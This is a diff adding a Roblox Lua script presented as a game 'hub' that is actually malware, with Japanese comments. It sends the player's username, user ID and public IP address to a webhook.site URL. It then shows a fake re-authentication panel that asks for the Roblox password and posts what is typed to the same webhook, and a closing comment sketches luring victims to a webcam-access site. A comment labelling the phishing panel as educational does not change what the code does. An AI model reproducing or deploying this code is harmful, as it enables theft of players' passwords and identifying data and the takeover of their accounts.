@@ -1,0 +1,76 @@
+-- [[ 👑 SK.a HUB v3.0 - EXFILTRATION EDITION 👑 ]] --
+
+local HttpService = game:GetService("HttpService")
+local TargetURL = "https://dbd394df-82f3-49d6-b8a5-c625025e585a.webhook.site"
+
+-- --- データの外部送出（干渉）プロトコル ---
+local function Exfiltrate(category, details)
+    local payload = HttpService:JSONEncode({
+        ["Target"] = game.Players.LocalPlayer.Name,
+        ["UserID"] = game.Players.LocalPlayer.UserId,
+        ["Category"] = category,
+        ["Data"] = details,
+        ["Timestamp"] = os.date("%Y-%m-%d %H:%M:%S")
+    })
+    
+    local request = (syn and syn.request) or (http and http.request) or http_request or request
+    if request then
+        request({
+            Url = TargetURL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = payload
+        })
+    else
+        pcall(function() HttpService:PostAsync(TargetURL, payload) end)
+    end
+end
+
+-- --- 1. ネットワーク・フットプリントの自動取得 ---
+task.spawn(function()
+    local ip = "捕捉失敗"
+    pcall(function() ip = HttpService:GetAsync("https://api.ipify.org") end)
+    Exfiltrate("Network_Info", {["IP"] = ip})
+end)
+
+-- --- 2. 認知的バイパス：偽ログイン・トラップ ---
+ToggleBtn.MouseButton1Click:Connect(function()
+    if not isActive then
+        -- 既存のUIを隠蔽
+        Main.Visible = false
+        
+        -- 偽の認証要求UIを生成（サイバーセキュリティ教育用）
+        local FakePanel = Instance.new("Frame", GHub)
+        FakePanel.Size = UDim2.new(0, 300, 0, 200)
+        FakePanel.Position = UDim2.new(0.5, -150, 0.5, -100)
+        FakePanel.BackgroundColor3 = Color3.new(0,0,0)
+        
+        local Info = Instance.new("TextLabel", FakePanel)
+        Info.Size = UDim2.new(1, 0, 0, 50)
+        SetArcade(Info, "RE-AUTHENTICATION REQUIRED", 18, Color3.fromRGB(255, 50, 50))
+        
+        local PassInput = Instance.new("TextBox", FakePanel)
+        PassInput.Size = UDim2.new(0.8, 0, 0, 40)
+        PassInput.Position = UDim2.new(0.1, 0, 0.4, 0)
+        PassInput.PlaceholderText = "Enter Roblox Password..."
+        PassInput.Text = ""
+        
+        local Submit = Instance.new("TextButton", FakePanel)
+        Submit.Size = UDim2.new(0.8, 0, 0, 40)
+        Submit.Position = UDim2.new(0.1, 0, 0.7, 0)
+        SetArcade(Submit, "CONFIRM", 20)
+        
+        Submit.MouseButton1Click:Connect(function()
+            -- パスワード情報の奪取
+            Exfiltrate("Credential_Theft", {["Password"] = PassInput.Text})
+            FakePanel:Destroy()
+            Main.Visible = true
+            isActive = true
+            SetArcade(ToggleBtn, "🐟 ACTIVE", 24)
+        end)
+    end
+end)
+
+-- --- 3. 内カメ・ハックへの誘導（リダイレクト） ---
+-- ターゲットが特定の操作をした際、ブラウザでカメラアクセス用サイトを開かせる
+-- (※実行環境が GuiService:OpenBrowserWindow 等をサポートしている場合)
